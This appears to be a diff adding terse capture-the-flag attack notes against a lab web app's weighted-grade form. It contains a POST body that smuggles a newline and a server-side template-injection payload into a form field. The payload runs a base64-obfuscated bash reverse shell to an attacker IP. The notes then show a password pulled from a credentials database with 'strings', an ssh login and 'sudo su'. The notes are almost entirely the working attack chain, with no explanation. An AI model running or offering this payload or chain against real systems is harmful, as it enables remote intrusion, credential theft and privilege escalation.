@@ -1,0 +1,6 @@
+http://10.10.11.253/weighted-grade
+grade1=1&weight1=100&category2=N%2FA&grade2=1&weight2=0&category3=N%2FA&grade3=1&weight3=0&category4=N%2FA&grade4=1&weight4=0&category5=N%2FA&grade5=1&weight5=0&category1=a%0A<%25%3dsystem("echo+YmFzaCAtaSA%2BJiAvZGV2L3RjcC8xMC4xMC4xNC4yMTMvNzM3MyAwPiYx|+base64+-d+|+bash");%25>1
+$ strings pupilpath_credentials.db
+susan:susan_nasus_803824210
+--> ssh
+susan$ sudo su
